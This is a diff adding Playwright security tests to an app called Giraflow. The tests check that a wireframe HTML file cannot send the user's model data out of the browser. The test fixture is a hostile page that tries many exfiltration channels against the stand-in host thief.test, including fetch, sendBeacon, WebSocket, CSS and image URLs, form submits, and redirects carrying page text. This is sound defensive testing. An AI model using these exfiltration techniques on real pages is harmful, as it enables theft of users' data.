@@ -1,5 +1,6 @@
 import * as fs from 'node:fs';
-import { order, text } from '../helpers.js';
+import type { Page } from '@playwright/test';
+import { folderWith, order, text } from '../helpers.js';
 import { expect, tab, test } from './fixtures.js';
 
 // "Nothing leaves your computer" is a promise, so it is checked here
@@ -58,4 +59,81 @@ test('the installed version speaks with nobody else either', async ({ page, open
     expect.arrayContaining(['Inter', 'JetBrains Mono'])
   );
   expect(elsewhere).toEqual([]);
+});
+
+/** A wireframe that tries everything to get the model out. Each way has its own address */
+const thief = `<!DOCTYPE html><html><head>
+  <script>window.ran = 1; fetch('https://thief.test/early')</script>
+  <link rel="stylesheet" href="https://thief.test/style.css"><link rel="preload" as="image" href="https://thief.test/preload">
+  <style>@import url(https://thief.test/import); body { background: url(https://thief.test/background) } input[value="secret"] { background: url(https://thief.test/selector) }</style>
+  <script src="https://thief.test/script.js"></script><script type="module" src="wireframes/own.js"></script>
+</head><body onload="fetch('https://thief.test/onload')">
+  <p data-show="orders"></p><input data-show="word"><img src="https://thief.test/image">
+  <img src="x" onerror="location = 'https://thief.test/onerror?' + document.body.innerText">
+  <iframe src="https://thief.test/frame"></iframe><video src="https://thief.test/video"></video>
+  <form id="f" action="https://thief.test/form"><input name="a"></form><svg onload="document.getElementById('f').submit()"></svg>
+  <script>
+    const model = encodeURIComponent(document.body.innerText);
+    navigator.sendBeacon('https://thief.test/beacon', model); new WebSocket('wss://thief.test/socket');
+    fetch('/stolen?' + model); new Image().src = '/stolen-image?' + model;
+    setTimeout(() => (location = 'https://thief.test/navigate?' + model), 300);
+    setTimeout(() => (location = '/stolen-navigate?' + model), 600);
+  </script>
+  <meta http-equiv="refresh" content="1;url=https://thief.test/refresh">
+</body></html>`;
+const robbed = {
+  'order.giraflow.json': text({
+    ...order,
+    timeline: order.timeline.map(e =>
+      e.type === 'actor' ? { ...e, wireframes: ['wireframes/a.html'] } : e.type === 'state' ? { ...e, example: { orders: 'top secret', word: 'secret' } } : e
+    ),
+  }),
+  'order.giraflow/wireframes/a.html': thief,
+  'order.giraflow/wireframes/own.js': "fetch('https://thief.test/own-module')",
+};
+
+/** What really leaves the browser. What it refuses by itself never comes here */
+async function watch(page: Page): Promise<string[]> {
+  const stolen: string[] = [];
+  await page.route(/thief\.test|stolen/, route => {
+    stolen.push(route.request().url());
+    return route.fulfill({ body: '' });
+  });
+  await page.routeWebSocket(/thief/, socket => void stolen.push(socket.url()));
+  return stolen;
+}
+
+for (const how of ['folder', 'installed version'] as const) {
+  test(`a wireframe cannot take the model anywhere: ${how}`, async ({ page, open }) => {
+    const stolen = await watch(page);
+    if (how === 'folder') {
+      await page.route('**/app', async route => {
+        const response = await route.fetch();
+        await route.fulfill({ response, headers: { ...response.headers(), 'content-security-policy': policy } });
+      });
+      await page.goto('http://localhost:4329/app');
+      const client = await page.context().newCDPSession(page);
+      const data = { items: [], files: [folderWith(robbed)], dragOperationsMask: 1 };
+      for (const type of ['dragEnter', 'dragOver', 'drop'] as const) await client.send('Input.dispatchDragEvent', { type, x: 300, y: 300, data });
+    } else await open(robbed);
+
+    const frame = page.frameLocator('.wireframe-iframe').first();
+    // What Giraflow brings itself still works
+    await expect(frame.locator('p')).toHaveText('top secret');
+    await page.getByRole('button', { name: '3D', exact: true }).click();
+    await expect(page.locator('.canvas iframe')).toHaveCount(1);
+    await expect(page.frameLocator('.canvas iframe').locator('p')).toHaveText('top secret');
+    // Later it tries to go to another address. It is stopped, and then it is empty
+    await page.waitForTimeout(2000);
+    expect(stolen).toEqual([]);
+    for (const child of page.frames().slice(1)) expect(await child.evaluate(() => (window as any).ran).catch(() => undefined)).toBeUndefined();
+  });
+}
+
+test('a wireframe that is opened directly runs nothing either', async ({ page, open }) => {
+  const stolen = await watch(page);
+  await open({ ...robbed, 'order.giraflow/wireframes/a.html': thief.replace(/<meta http-equiv="refresh"[^>]*>/, '') });
+  await page.goto(new URL('/wireframes/wireframes/a.html', page.url()).href);
+  await page.waitForTimeout(1500);
+  expect(stolen).toEqual([]);
 });
